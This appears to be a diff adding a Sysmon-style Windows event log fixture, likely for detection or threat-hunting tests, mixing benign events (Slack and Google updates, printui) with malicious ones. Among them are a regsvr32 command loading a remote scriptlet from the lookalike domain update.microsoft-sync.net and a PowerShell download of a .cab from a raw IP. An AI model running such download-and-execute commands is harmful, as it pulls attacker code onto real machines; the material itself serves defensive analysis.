@@ -1,0 +1,85 @@
+<Events>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:02:14.000Z</Data>
+<Data Name="EventID">1</Data>
+<Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+<Data Name="ProcessId">7100</Data>
+<Data Name="CommandLine">powershell -NoProfile -Command "Invoke-WebRequest -Uri http://20.70.254.11/wu.cab -OutFile $env:TEMP\wu.cab"</Data>
+<Data Name="User">WVVM\SYSTEM</Data>
+<Data Name="ParentImage">C:\Windows\System32\svchost.exe</Data>
+<Data Name="ParentProcessId">1012</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:02:16.000Z</Data>
+<Data Name="EventID">11</Data>
+<Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+<Data Name="TargetFilename">C:\Windows\Temp\wu.cab</Data>
+<Data Name="ProcessId">7100</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:02:28.000Z</Data>
+<Data Name="EventID">1</Data>
+<Data Name="Image">C:\Windows\System32\rundll32.exe</Data>
+<Data Name="ProcessId">7432</Data>
+<Data Name="CommandLine">rundll32.exe C:\Windows\System32\printui.dll,PrintUIEntry /il</Data>
+<Data Name="User">WVVM\LocalAdmin</Data>
+<Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+<Data Name="ParentProcessId">3900</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:02:37.000Z</Data>
+<Data Name="EventID">1</Data>
+<Data Name="Image">C:\Windows\System32\schtasks.exe</Data>
+<Data Name="ProcessId">7604</Data>
+<Data Name="CommandLine">schtasks.exe /Create /TN GoogleUpdateTaskMachineUA /TR C:\Program Files\Google\Update\GoogleUpdate.exe /sc minute /mo 60</Data>
+<Data Name="User">WVVM\SYSTEM</Data>
+<Data Name="ParentImage">C:\Program Files\Google\Update\GoogleUpdate.exe</Data>
+<Data Name="ParentProcessId">6980</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:02:45.000Z</Data>
+<Data Name="EventID">1</Data>
+<Data Name="Image">C:\Users\LocalAdmin\AppData\Roaming\Slack\slack.exe</Data>
+<Data Name="ProcessId">7712</Data>
+<Data Name="CommandLine">"slack.exe" --update</Data>
+<Data Name="User">WVVM\LocalAdmin</Data>
+<Data Name="ParentImage">C:\Program Files\Slack\slack.exe</Data>
+<Data Name="ParentProcessId">4410</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:02:47.000Z</Data>
+<Data Name="EventID">11</Data>
+<Data Name="Image">C:\Users\LocalAdmin\AppData\Roaming\Slack\slack.exe</Data>
+<Data Name="TargetFilename">C:\Users\LocalAdmin\AppData\Roaming\Slack\logs\update.log</Data>
+<Data Name="ProcessId">7712</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:03:12.000Z</Data>
+<Data Name="EventID">1</Data>
+<Data Name="Image">C:\Windows\System32\regsvr32.exe</Data>
+<Data Name="ProcessId">8220</Data>
+<Data Name="CommandLine">regsvr32.exe /s /n /u /i:http://update.microsoft-sync.net/v2/pl.txt scrobj.dll</Data>
+<Data Name="User">WVVM\LocalAdmin</Data>
+<Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+<Data Name="ParentProcessId">3900</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:03:13.000Z</Data>
+<Data Name="EventID">22</Data>
+<Data Name="Image">C:\Windows\System32\regsvr32.exe</Data>
+<Data Name="ProcessId">8220</Data>
+<Data Name="QueryName">update.microsoft-sync.net</Data>
+<Data Name="QueryStatus">0</Data>
+<Data Name="QueryResults">45.142.212.61;</Data>
+</EventData></Event>
+<Event><EventData>
+<Data Name="UtcTime">2026-03-21T14:03:13.000Z</Data>
+<Data Name="EventID">3</Data>
+<Data Name="Image">C:\Windows\System32\regsvr32.exe</Data>
+<Data Name="ProcessId">8220</Data>
+<Data Name="DestinationIp">45.142.212.61</Data>
+<Data Name="DestinationPort">80</Data>
+<Data Name="Protocol">tcp</Data>
+<Data Name="Initiated">true</Data>
+</EventData></Event>
+</Events>
